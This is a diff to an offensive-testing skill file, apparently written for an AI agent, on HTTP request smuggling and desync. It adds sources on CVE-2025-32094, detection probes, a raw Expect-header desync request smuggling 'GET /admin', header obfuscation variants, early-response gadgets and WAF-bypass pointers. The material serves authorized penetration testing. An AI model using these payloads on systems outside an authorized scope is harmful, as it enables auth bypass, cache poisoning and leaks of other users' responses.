@@ -1,7 +1,7 @@
 ---
 name: godmode-request-smuggling
-description: "HTTP request smuggling / desync for authorized web testing: detect and exploit CL.TE, TE.CL, TE.TE, and the modern CL.0 / 0.CL / H2.CL / H2.TE classes, plus HTTP/2-to-HTTP/1.1 downgrade desync, HTTP/2 CRLF/header injection, client-side (browser-powered) desync, and Expect-header desync. Covers safe timing and differential detection, response-queue poisoning, request tunnelling, front-end auth bypass, cache poisoning via desync, and the Burp HTTP Request Smuggler / Turbo Intruder workflow. Load when a target sits behind a reverse proxy, CDN, or load balancer and you want to test for desync, or when triaging odd 4xx/timeouts, cross-user response bleed, or front-end/back-end header disagreement."
-version: "1.0.0"
+description: "HTTP request smuggling / desync for authorized web testing: detect and exploit CL.TE, TE.CL, TE.TE, and the modern CL.0 / 0.CL / H2.CL / H2.TE classes, plus HTTP/2-to-HTTP/1.1 downgrade desync, HTTP/2 CRLF/header injection, client-side (browser-powered) desync, Expect-header desync, and early-response gadgets (James Kettle, 'HTTP/1.1 Must Die', 2025). Covers safe timing and differential detection, response-queue poisoning, request tunnelling, front-end auth bypass, cache poisoning via desync, and the Burp HTTP Request Smuggler v3 / Turbo Intruder / http1mustdie workflow. Companion arsenal.md (every probe + exploit body per class) and bypasses.md. Load when a target sits behind a reverse proxy, CDN, or load balancer and you want to test for desync, or when triaging odd 4xx/timeouts, cross-user response bleed, or front-end/back-end header disagreement."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application behind a chain of HTTP proxies / CDN / load balancer"
@@ -77,6 +77,22 @@ sources:
   - title: "HackTricks — HTTP Request Smuggling / HTTP Desync Attack"
     url: "https://book.hacktricks.xyz/pentesting-web/http-request-smuggling"
     kind: research
+  - title: "Akamai — CVE-2025-32094 HTTP request smuggling (folded Expect + OPTIONS-with-body)"
+    url: "https://www.akamai.com/blog/security/cve-2025-32094-http-request-smuggling"
+    date: "2025-08"
+    kind: advisory
+  - title: "NVD — CVE-2025-32094 (Akamai, HTTP request smuggling, CWE-444)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-32094"
+    date: "2025-08"
+    kind: cve
+  - title: "PortSwigger — HTTP/1.1 Must Die: Conquering the 0.CL Challenge (early-response gadgets)"
+    url: "https://portswigger.net/blog/http-1-1-must-die-conquering-the-0-cl-challenge"
+    date: "2025"
+    kind: research
+  - title: "http1mustdie.com — desync endgame scanner / disclosures"
+    url: "https://http1mustdie.com/"
+    date: "2025"
+    kind: tool
 ---
 
 # HTTP Request Smuggling / Desync — Offensive Testing Methodology
@@ -277,13 +293,55 @@ fetch('https://target.example/vuln-endpoint', {
 
 ---
 
+## Payload Arsenal
+
+The exploit bodies above cover the primary vectors inline. The **exhaustive set** — every detection probe and exploit body per class (CL.TE, TE.CL, TE.TE obfuscations, H2.CL, H2.TE, H2 CRLF, CL.0, 0.CL, Expect-based CL.0 + obfuscated variant, early-response gadgets, client-side `fetch` PoCs) with the exact bytes and the response that confirms each — is in [`arsenal.md`](arsenal.md). Disable "Update Content-Length" in Burp and send over one connection. Authorized scope; self-targeted PoCs only.
+
+### Detection probe quick-reference (safe, timing/differential)
+
+```text
+CL.TE   : TE:chunked + CL:4, body "1\r\nA\r\nX"           -> hang = back-end waits for chunk
+TE.CL   : TE:chunked + CL:6, chunked body                 -> use HTTP Request Smuggler diff probe (socket wedge risk)
+CL.0    : POST a body-ignoring route (static/redirect/OPTIONS), CL>0 -> smuggled line hits next req
+0.CL    : needs an EARLY-RESPONSE GADGET (route that replies before reading body) -> then confirm as CL.0
+H2.*    : send real HTTP/2, inject transfer-encoding / content-length / CRLF in a header value
+Expect  : Expect: 100-continue (folded/obfuscated) to split framing (CVE-2025-32094 class)
+```
+
+### Expect-based desync (2025 — Kettle "desync endgame" / Akamai CVE-2025-32094 class)
+
+```http
+POST / HTTP/1.1
+Host: target.example
+Content-Length: 39
+Expect: 100-continue
+
+GET /admin HTTP/1.1
+Host: target.example
+
+```
+
+> A front-end that mishandles `Expect: 100-continue` (especially folded/obfuscated, e.g. a leading space or duplicate) can desync against a back-end that ignores or honours it differently — the Akamai case combined a rewritten-but-unhonoured folded `Expect` with mis-forwarded OPTIONS-with-body. Try obfuscated forms: `Expect:[tab]100-continue`, duplicate `Expect`, `Expect: y 100-continue`.
+
+### Early-response gadget (unlocks 0.CL)
+
+```text
+Find a route that responds BEFORE consuming the body: large static file, a redirect (301/302),
+an error (400/404/405), or reserved Windows/IIS device names (con, nul, aux, ...) that trigger
+an instant response. The premature response desyncs the socket -> convert 0.CL to CL.0 to confirm.
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Keep this dated and sourced; verify any CVE/version against the vendor advisory before reporting.
 
 | Date | Technique / research | Applies to | Notes / Source |
 |---|---|---|---|
-| 2025-08 | **CL.0 / 0.CL, Expect-based desync, "visible" desync probes** — HTTP/1.1 Must Die: the desync endgame | HTTP/1.1 upstream behind CDNs; many vendors | Expands taxonomy beyond CL/TE; new probe methodology (PortSwigger / Black Hat USA 2025) |
+| 2025-08 | **CVE-2025-32094** — Expect-header request smuggling: edge rewrote but did not honour a folded `Expect`, plus mis-forwarded OPTIONS-with-body, desyncing two Akamai tiers | Akamai Ghost edge (pre-2025-03-26; platform-fixed) | Akamai advisory + NVD (CWE-444); reported via bug bounty Mar 2025, no evidence of exploitation |
+| 2025-08 | **0.CL via early-response gadgets** — 0.CL (long thought unexploitable) becomes viable when a route replies before reading the body (static files, redirects, reserved IIS device names); convert to CL.0 to confirm | HTTP/1.1 upstream behind CDNs | PortSwigger "Conquering the 0.CL Challenge" / Black Hat USA 2025 |
+| 2025-08 | **CL.0 / 0.CL / Expect-based desync + "visible" desync probes** — HTTP/1.1 Must Die: the desync endgame; mass-affected CDNs (Akamai, Netlify) and apps (T-Mobile, GitLab in the disclosure history) | HTTP/1.1 upstream behind CDNs; many vendors | Expands taxonomy beyond CL/TE; new probe methodology + HTTP Request Smuggler v3 (PortSwigger / Black Hat USA 2025) |
 | 2022-08 | **Browser-powered / client-side desync** (CL.0, victim-triggered via `fetch`) | Endpoints that ignore request body, reachable cross-origin | No MITM needed; weaponizes the victim's own browser connection pool |
 | 2021-08 | **HTTP/2 downgrade desync (H2.CL/H2.TE), HTTP/2 CRLF/header injection, request splitting/tunnelling** | Edges that downgrade HTTP/2 → HTTP/1.1 upstream | Still the most productive class on modern CDNs ("HTTP/2: The Sequel is Always Worse") |
 | 2019-08 | **CL.TE / TE.CL / TE.TE timing + differential methodology** | HTTP/1.1 proxy chains | The canonical foundation ("Request Smuggling Reborn") |
@@ -294,7 +352,7 @@ End-to-end HTTP/2 (no downgrade) neutralizes most of this — the single best re
 
 ## WAF / Filter / Defense Bypass
 
-Desync is itself a premier WAF bypass: the front-end WAF inspects the *visible* request while the smuggled prefix slips to the back-end un-inspected (request tunnelling). HTTP/2 header injection also sidesteps HTTP/1-oriented signature rules. See `godmode-waf-bypass` for header-mutation and chunked-encoding tricks that pair with TE.TE obfuscation.
+Desync is itself a premier WAF bypass: the front-end WAF inspects the *visible* request while the smuggled prefix slips to the back-end un-inspected (request tunnelling). HTTP/2 header injection also sidesteps HTTP/1-oriented signature rules. The **full TE.TE obfuscation set, HTTP/2 CRLF-injection variants, and chunk-extension / line-folding tricks** that collapse a hardened stack into an exploitable one are in [`bypasses.md`](bypasses.md). See `godmode-waf-bypass` for header-mutation and chunked-encoding tricks that pair with TE.TE obfuscation.
 
 ---
 
